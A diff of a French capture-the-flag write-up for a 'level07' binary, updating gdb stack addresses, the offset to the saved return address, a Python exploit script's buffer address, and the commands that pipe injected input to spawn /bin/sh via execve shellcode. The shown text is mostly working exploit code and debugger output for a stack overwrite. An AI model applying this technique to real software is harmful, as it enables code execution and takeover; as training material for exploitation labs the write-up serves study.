@@ -117,11 +117,13 @@ r
 info frame
 ```
 ```
-Stack level 0, frame at 0xffffd710:
+nfo frame
+Stack level 0, frame at 0xffffd590:
  eip = 0x8048723 in main; saved eip 0xf7e45513
- ...
+ Arglist at unknown address.
+ Locals at unknown address, Previous frame's sp is 0xffffd590
  Saved registers:
-  eip at 0xffffd70c          <-- adresse du RET sauvegarde
+  eip at 0xffffd58c          <-- adresse du RET sauvegarde
 ```
 
 
@@ -131,8 +133,8 @@ Stack level 0, frame at 0xffffd710:
 ```
 b *0x08048795
 r
-x/wx $esp+0x24
-0xffffd544:     0x00000000
+x $esp+0x24
+0xffffd3c4:	0x00000000
 ```
 
 
@@ -140,7 +142,7 @@ x/wx $esp+0x24
 **c) Calcul** :
 
 ```
-(gdb) p 0xffffd70c - 0xffffd544
+(gdb) p 0xffffd58c - 0xffffd3c4
 $1 = 456
 (gdb) p 456 / 4
 $2 = 114
@@ -205,7 +207,7 @@ cd 80            int 0x80            ; execve("/bin//sh", argv, NULL)
 from __future__ import print_function
 import struct
 
-BUF  = 0xffffd524     # adresse du buffer
+BUF  = 0xffffd3c4      # adresse du buffer
 RET  = 114            # index de RET
 WRAP  = 1073741824    # 2**30
 SLED = 40             # nb de indexs de NOP devant le shellcode (grosse marge)
@@ -250,8 +252,8 @@ print("quit")
 ## 6. Exécution
 
 ```bash
-python inj.py > inj      # genere le fichier de commandes (48 store + quit)
-cat inj - | ./level07    # garde stdin ouvert (le '-')
+python /tmp/inj.py > /tmp/inj      # genere le fichier de commandes (48 store + quit)
+cat /tmp/inj - | ./level07    # garde stdin ouvert (le '-')
 ```
 
 Le `-` après `cat inj` est essentiel : une fois le fichier épuisé par l'executable , stdin reste ouvert pour que  `/bin/sh` attende les commandes
